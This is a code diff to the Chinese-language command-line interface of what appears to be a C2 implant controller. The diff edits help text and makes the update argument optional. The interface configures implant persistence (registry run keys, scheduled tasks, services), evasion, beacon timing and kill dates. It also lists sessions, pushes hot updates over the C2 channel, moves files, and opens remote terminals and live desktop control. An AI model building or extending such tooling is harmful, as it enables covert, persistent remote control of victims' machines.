@@ -217,9 +217,9 @@ def main(argv=None):
     gp.add_argument("--persist-method", default=None,
                     help="持久化方式: auto/run/run_hklm/startup/schtask/service")
     gp.add_argument("--debug", action="store_true", help="植入体开启调试输出")
-    gp.add_argument("--endpoints", default="", help="F2 端点 JSON 数组")
-    gp.add_argument("--rhythm", default="", help="F3 节律策略 JSON 对象")
-    gp.add_argument("--mesh", default="", help="F6 mesh 配置 JSON 对象（可含 relay_port）")
+    gp.add_argument("--endpoints", default="", help="端点 JSON 数组")
+    gp.add_argument("--rhythm", default="", help="节律策略 JSON 对象")
+    gp.add_argument("--mesh", default="", help="mesh 配置 JSON 对象（可含 relay_port）")
     gp.add_argument("--evasion", choices=["on", "off"], default=None)
     gp.add_argument("--auto-ops", choices=["on", "off"], default=None)
     gp.add_argument("--auto-ops-level", choices=["full", "safe", "adaptive"], default=None)
@@ -286,19 +286,20 @@ def main(argv=None):
     lp = sub.add_parser("sessions", help="列出会话")
     lp.set_defaults(func=cmd_sessions)
 
-    up2 = sub.add_parser("update", help="F1 给会话下发热更新并等待完成")
+    up2 = sub.add_parser("update", help="给会话下发热更新并等待完成")
     up2.add_argument("session")
-    up2.add_argument("payload", help="服务端 payloads 目录中的文件名")
+    up2.add_argument("payload", nargs="?", default="",
+                     help="可选；省略时自动选择当前平台最新构建包")
     up2.add_argument("--url-base", default="", help="下载根地址；inband 时可省略")
     up2.add_argument("--inband", action="store_true", help="走当前 C2 通道 update_chunk")
     up2.add_argument("-t", "--timeout", type=int, default=90)
     up2.set_defaults(func=cmd_update)
 
-    pf2 = sub.add_parser("profile", help="F7 查询会话环境画像与对抗建议")
+    pf2 = sub.add_parser("profile", help="查询会话环境画像与对抗建议")
     pf2.add_argument("session")
     pf2.set_defaults(func=cmd_profile)
 
-    cfp = sub.add_parser("config", help="F9 查询/热更新会话配置（sleep/jitter/rhythm/endpoints/kill_date）或 wake")
+    cfp = sub.add_parser("config", help="查询/热更新会话配置（sleep/jitter/rhythm/endpoints/kill_date）或 wake")
     cfp.add_argument("session")
     cfp.add_argument("--sleep", type=int, default=None)
     cfp.add_argument("--jitter", type=int, default=None)
@@ -310,7 +311,7 @@ def main(argv=None):
     cfp.add_argument("--wake", action="store_true")
     cfp.set_defaults(func=cmd_config)
 
-    xp = sub.add_parser("xfer", help="F5 分块 gzip 传输")
+    xp = sub.add_parser("xfer", help="分块 gzip 传输")
     xp.add_argument("direction", choices=["get", "put"])
     xp.add_argument("session")
     xp.add_argument("remote")
@@ -319,7 +320,7 @@ def main(argv=None):
     xp.add_argument("-t", "--timeout", type=int, default=300)
     xp.set_defaults(func=cmd_xfer)
 
-    tp = sub.add_parser("term", help="F4 PTY 终端 REST 操作")
+    tp = sub.add_parser("term", help="PTY 终端 REST 操作")
     tp.add_argument("action", choices=["open", "input", "close", "list", "status"],
                     help="open: 目标是会话 id；input/close/status: 目标是流 id；list: 可按会话 id 过滤")
     tp.add_argument("session", nargs="?", default="", metavar="SESSION_OR_STREAM",
@@ -328,7 +329,7 @@ def main(argv=None):
     tp.add_argument("--data", default="")
     tp.set_defaults(func=cmd_term)
 
-    dkp = sub.add_parser("desk", help="F8 实时桌面 API 操作")
+    dkp = sub.add_parser("desk", help="实时桌面 API 操作")
     dkp.add_argument("action", choices=["open", "input", "tune", "close", "status"],
                      help="open: 目标是会话 id；input/tune/close/status: 目标是桌面流 id")
     dkp.add_argument("session", nargs="?", default="", metavar="SESSION_OR_STREAM",
